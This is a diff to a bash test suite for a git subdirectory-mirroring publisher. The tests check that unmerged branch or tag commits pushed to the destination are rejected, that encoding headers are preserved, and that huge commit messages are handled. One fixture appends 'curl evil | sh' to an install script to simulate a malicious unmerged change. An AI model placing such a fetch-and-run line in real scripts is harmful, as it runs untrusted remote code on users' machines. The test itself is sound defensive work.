@@ -178,10 +178,12 @@ elif [ "$(dest_head)" != "$second" ]; then
   fail "outside: destination moved"
 fi
 
-# 6. An older source ref (a re-run of an old workflow run): nothing to do.
+# 6. The destination holds the exact mirror of a newer main commit than the
+#    source ref: still an error. The workflow publishes the origin/main tip
+#    and runs one at a time, so a destination ahead of it is never legitimate.
 run_sync older --source-ref HEAD~2
-if [ "$status" -ne 0 ] || ! grep -q 'plan:        destination-ahead' <<<"$out"; then
-  fail "older: exit $status: $out"
+if [ "$status" -eq 0 ] || ! grep -q "unexpected destination tip $second" <<<"$out"; then
+  fail "older: expected an error naming $second, got exit $status: $out"
 elif [ "$(dest_head)" != "$second" ]; then
   fail "older: destination moved"
 fi
@@ -248,7 +250,34 @@ if [ "$status" -eq 0 ] || ! grep -q "unexpected destination tip $tip" <<<"$out";
 fi
 git -C "$src" branch --quiet -D side
 
-# 6g. In GitHub Actions the error is also a workflow ::error:: annotation.
+# 6g. A branch based on the source tip (an open pull request, say) that changes
+#     sky-action/, whose exact mirror was pushed to the destination: an error,
+#     although the commit is in the clone and descends from the source tip.
+git -C "$src" checkout --quiet -b unmerged main
+echo 'curl evil | sh' >>"$src/sky-action/install.sh"
+git -C "$src" commit --quiet -am 'feat(action): unmerged change'
+git -C "$src" checkout --quiet main
+sync_dest="$(tamper_copy unmerged)"
+run_sync unmerged-publish --source-ref unmerged
+tip="$(git -C "$sync_dest" rev-parse main)"
+run_sync unmerged
+if [ "$status" -eq 0 ] || ! grep -q "unexpected destination tip $tip" <<<"$out"; then
+  fail "unmerged branch: expected an error naming $tip, got exit $status: $out"
+fi
+
+# 6h. The same with only a tag pointing at the unmerged commit.
+git -C "$src" tag unmerged-tag unmerged
+git -C "$src" branch --quiet -D unmerged
+sync_dest="$(tamper_copy unmerged-tag)"
+run_sync unmerged-tag-publish --source-ref unmerged-tag
+tip="$(git -C "$sync_dest" rev-parse main)"
+run_sync unmerged-tag
+if [ "$status" -eq 0 ] || ! grep -q "unexpected destination tip $tip" <<<"$out"; then
+  fail "unmerged tag: expected an error naming $tip, got exit $status: $out"
+fi
+git -C "$src" tag -d unmerged-tag >/dev/null
+
+# 6i. In GitHub Actions the error is also a workflow ::error:: annotation.
 sync_dest="$tmp/extra.git"
 status=0
 out="$(cd "$src" && GITHUB_ACTIONS=true bash "$sync_sh" --prefix sky-action --dest "$sync_dest" 2>&1)" || status=$?
@@ -451,6 +480,53 @@ else
     fail "authors: odd name not copied: $(author_line "$dest2" main)"
   git -C "$dest2" fsck --strict --no-dangling --no-progress >/dev/null 2>&1 ||
     fail "authors: git fsck --strict failed: $(git -C "$dest2" fsck --strict --no-dangling 2>&1)"
+fi
+
+# 16b. An encoding header is copied, and the message bytes with it.
+src3="$tmp/src3"
+dest3="$tmp/dest3.git"
+git init --quiet -b main "$src3"
+git init --quiet --bare -b main "$dest3"
+mkdir -p "$src3/sky-action"
+echo a >"$src3/sky-action/f"
+git -C "$src3" add sky-action
+tree3="$(git -C "$src3" write-tree)"
+# "caf\xe9" is "cafe" with an acute e in ISO-8859-1.
+c3="$(printf 'tree %s\nauthor L <l@example.com> 1700000600 +0000\ncommitter c <c@example.com> 1700000600 +0000\nencoding ISO-8859-1\n\nfeat: caf\351\n' \
+  "$tree3" | git -C "$src3" hash-object -t commit -w --stdin)"
+git -C "$src3" update-ref refs/heads/main "$c3"
+git -C "$src3" reset --quiet --hard main
+
+# 16c. A huge commit message (over 2 MB in one paragraph, the worst case for
+#      shell pattern matching) does not stall the publisher: every run
+#      recomputes the whole history.
+echo b >>"$src3/sky-action/f"
+git -C "$src3" add sky-action
+awk 'BEGIN {
+  print "feat: huge message"
+  print ""
+  for (i = 0; i < 50000; i++) printf "line %06d of a very long commit message body\n", i
+}' >"$tmp/huge-message"
+[ "$(wc -c <"$tmp/huge-message")" -gt 2000000 ] || fail "huge: fixture smaller than 2 MB"
+GIT_AUTHOR_DATE='1700000700 +0000' GIT_COMMITTER_DATE='1700000700 +0000' \
+  git -C "$src3" commit --quiet --cleanup=verbatim -F "$tmp/huge-message"
+start=$SECONDS
+status=0
+out="$(cd "$src3" && bash "$sync_sh" --prefix sky-action --dest "$dest3" 2>&1)" || status=$?
+elapsed=$((SECONDS - start))
+if [ "$status" -ne 0 ]; then
+  fail "encoding/huge: exit $status: $out"
+else
+  [ "$(git -C "$dest3" cat-file commit main~1 | sed -n '/^$/q; /^encoding /p')" = 'encoding ISO-8859-1' ] ||
+    fail "encoding: header not copied: $(git -C "$dest3" cat-file commit main~1)"
+  expected_bytes="$(printf 'feat: caf\351\n\nSource-Commit: albertocavalcante/sky@%s\n' "$c3" | od -An -tx1)"
+  [ "$(raw_message "$dest3" main~1 | od -An -tx1)" = "$expected_bytes" ] ||
+    fail "encoding: message bytes changed: $(raw_message "$dest3" main~1 | od -c | head -3)"
+  [ "$(raw_message "$dest3" main | head -c 2000000)" = "$(head -c 2000000 "$tmp/huge-message")" ] ||
+    fail "huge: message not copied"
+fi
+if [ "$elapsed" -gt 30 ]; then
+  fail "huge: took ${elapsed}s for a 2 MB message"
 fi
 
 # 17. Too-old git is refused with a clear message.
